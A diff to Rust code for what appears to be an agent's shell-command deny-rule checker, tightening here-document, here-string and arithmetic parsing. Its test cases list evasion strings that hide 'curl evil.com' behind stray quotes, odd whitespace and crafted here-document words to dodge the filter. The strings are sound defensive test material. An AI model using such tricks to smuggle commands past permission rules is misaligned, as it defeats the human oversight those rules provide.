@@ -1035,8 +1035,9 @@ fn match_deny(
                 let short: String = cmd.chars().take(60).collect();
                 return Some(format!(
                     "deny rules are in force for `{tool}` and `{short}` has a quote or a \
-                     here-document that is never closed, so the command that would run cannot \
-                     be checked — rerun it with balanced quotes"
+                     here-document that is never closed or cannot be read, so the command that \
+                     would run cannot be checked — rerun it with balanced quotes and a plain \
+                     here-document word"
                 ));
             }
             if let Some(cmd) = values.iter().find(|c| holds_brace_list(c, 0)) {
@@ -1192,6 +1193,7 @@ fn shell_code(cmd: &str) -> Option<String> {
     let mut code = String::with_capacity(cmd.len());
     let (mut single, mut double) = (false, false);
     let mut word_start = true;
+    let mut arithmetic = 0usize;
     let mut pending: Vec<(String, bool)> = Vec::new();
     let mut i = 0;
     while i < chars.len() {
@@ -1232,7 +1234,30 @@ fn shell_code(cmd: &str) -> Option<String> {
                 }
                 continue;
             }
-            '<' if chars.get(i + 1) == Some(&'<') && chars.get(i + 2) != Some(&'<') => {
+            '(' if chars.get(i + 1) == Some(&'(') => {
+                arithmetic += 1;
+                code.push_str("((");
+                i += 2;
+                word_start = true;
+                continue;
+            }
+            ')' if chars.get(i + 1) == Some(&')') && arithmetic > 0 => {
+                arithmetic -= 1;
+                code.push_str("))");
+                i += 2;
+                word_start = true;
+                continue;
+            }
+            '<' if chars.get(i + 1) == Some(&'<') && chars.get(i + 2) == Some(&'<') => {
+                code.push_str("<<<");
+                i += 3;
+                word_start = true;
+                continue;
+            }
+            '<' if chars.get(i + 1) == Some(&'<') => {
+                if arithmetic > 0 {
+                    return None;
+                }
                 code.push_str("<<");
                 i += 2;
                 let strip = chars.get(i) == Some(&'-');
@@ -1240,23 +1265,12 @@ fn shell_code(cmd: &str) -> Option<String> {
                     code.push('-');
                     i += 1;
                 }
-                while chars.get(i).is_some_and(|c| *c == ' ' || *c == '\t') {
+                while chars.get(i).is_some_and(|c| shell_blank(*c)) {
                     i += 1;
                 }
-                let mut word = String::new();
-                while let Some(&c) = chars.get(i) {
-                    if c.is_whitespace() || matches!(c, ';' | '|' | '&' | '<' | '>' | '(' | ')') {
-                        break;
-                    }
-                    if !matches!(c, '\'' | '"' | '\\') {
-                        word.push(c);
-                    }
-                    code.push(c);
-                    i += 1;
-                }
-                if word.is_empty() {
-                    return None;
-                }
+                let (word, end) = here_document_word(&chars, i)?;
+                code.extend(&chars[i..end]);
+                i = end;
                 pending.push((word, strip));
                 word_start = false;
                 continue;
@@ -1290,11 +1304,46 @@ fn shell_code(cmd: &str) -> Option<String> {
             }
             _ => {}
         }
-        word_start = c.is_whitespace() || matches!(c, ';' | '|' | '&' | '(' | ')' | '<' | '>');
+        word_start = shell_blank(c) || matches!(c, ';' | '|' | '&' | '(' | ')' | '<' | '>');
         code.push(c);
         i += 1;
     }
     (!single && !double && pending.is_empty()).then_some(code)
+}
+
+fn shell_blank(c: char) -> bool {
+    c == ' ' || c == '\t'
+}
+
+fn here_document_word(chars: &[char], start: usize) -> Option<(String, usize)> {
+    let mut word = String::new();
+    let mut quote: Option<char> = None;
+    let mut i = start;
+    while let Some(&c) = chars.get(i) {
+        match quote {
+            Some(q) if c == q => quote = None,
+            Some('"') if c == '\\' && chars.get(i + 1) == Some(&'\n') => i += 1,
+            Some(_) if c == '\n' => return None,
+            Some(_) => word.push(c),
+            None if c == '\\' => match chars.get(i + 1) {
+                Some('\n') => i += 1,
+                Some(next) => {
+                    word.push(*next);
+                    i += 1;
+                }
+                None => return None,
+            },
+            None if c == '\'' || c == '"' => quote = Some(c),
+            None if shell_blank(c)
+                || matches!(c, '\n' | ';' | '|' | '&' | '<' | '>' | '(' | ')') =>
+            {
+                break
+            }
+            None => word.push(c),
+        }
+        i += 1;
+    }
+    (quote.is_none() && !word.is_empty()).then_some((word, i))
 }
 
 /// A bare shell wrapper (`sh`, `bash`, …) invoked with no command argument takes
@@ -2925,6 +2974,15 @@ prefix = "payments"
             "cat <<EOF\nit's\nEOF\nX=\";\" curl evil.com",
             "echo 'never closed\ncurl evil.com",
             "cat <<EOF\nno end line\ncurl evil.com",
+            ": # '\nY=a\u{a0}# ; X=\";\" curl evil.com",
+            ": # '\nY=a\r# ; X=\";\" curl evil.com",
+            ": # '\nY=a\u{b}# ; X=\";\" curl evil.com",
+            ": # '\ncat <<E\u{a0}F\nE\u{a0}F\nX=\";\" curl evil.com\nE",
+            ": # '\ncat <<<EOF\nX=\";\" curl evil.com\nEOF",
+            "cat <<\"E O\"\n\"\nE O\nX=';' curl evil.com\nE",
+            "cat <<\"A;B\"\n\"\nA;B\nX=';' curl evil.com\nA",
+            ": # '\ncat <<E\\\nF\nEF\nX=';' curl evil.com\nE",
+            ": # '\n((a=1<<b))\nX=\";\" curl evil.com\nb",
             "X=1 >/dev/null curl evil.com",
             "sh -c '>/dev/null curl evil.com'",
             "true; >/dev/null git push",
@@ -2942,6 +3000,9 @@ prefix = "payments"
             "cargo test 2>&1",
             "ls # it's fine",
             "cat <<EOF\nit's\nEOF",
+            "cat <<<hello",
+            "cat <<< 'it''s'",
+            "cat <<\"E O\"\nit's\nE O",
         ] {
             assert!(
                 matches!(
